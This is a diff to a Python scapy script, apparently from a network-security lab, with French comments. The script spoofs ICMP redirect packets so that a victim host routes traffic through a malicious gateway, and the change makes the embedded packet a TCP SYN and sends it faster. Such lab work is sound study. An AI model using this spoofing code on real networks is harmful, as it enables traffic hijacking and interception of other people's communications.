@@ -7,7 +7,7 @@ import sys
 import threading
 import time
 
-from scapy.all import ICMP, IP, UDP, Raw, send, sniff
+from scapy.all import ICMP, IP, TCP, Raw, send, sniff
 
 VICTIM = "10.9.0.5"
 DEST = "192.168.60.5"
@@ -33,10 +33,10 @@ def redirect():
     # type=5 (redirect), code=1 (redirect pour l'hote). gw = routeur malveillant.
     # Le paquet encapsule ip2 doit ressembler au trafic qui a declenche la redirection.
     pkt = IP(src=REAL_GW, dst=VICTIM) / ICMP(type=5, code=1, gw=MAL_GW) / \
-        IP(src=VICTIM, dst=DEST) / UDP()
+        IP(src=VICTIM, dst=DEST) / TCP(dport=PORT, flags="S")
     while not stop:
         send(pkt, verbose=0)
-        time.sleep(1)
+        time.sleep(0.5)
 
 
 threading.Thread(target=redirect, daemon=True).start()
